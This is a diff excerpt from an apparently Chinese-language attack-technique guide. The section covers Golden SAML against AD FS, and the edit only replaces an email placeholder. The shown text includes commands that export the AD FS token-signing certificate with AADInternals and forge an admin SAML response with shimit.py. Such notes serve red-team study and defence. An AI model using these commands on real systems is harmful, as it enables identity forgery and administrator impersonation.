@@ -149,7 +149,7 @@ AD FS 使用 Token Signing 证书签名 SAML Response。攻击者提取该私钥
 # 从 AD FS 服务器导出 Token Signing 证书
 Export-AADIntADFSSigningCertificate
 # 使用 shimit 伪造 SAML Response
-python shimit.py -idp http://adfs.domain.com/adfs/services/trust -pk key.pem -c cert.pem -u domain\admin -n <EMAIL-REDACTED> -r ADFS-admin -id 123456789012
+python shimit.py -idp http://adfs.domain.com/adfs/services/trust -pk key.pem -c cert.pem -u domain\admin -n user@example.com -r ADFS-admin -id 123456789012
 ```
 
 ### Domain Services
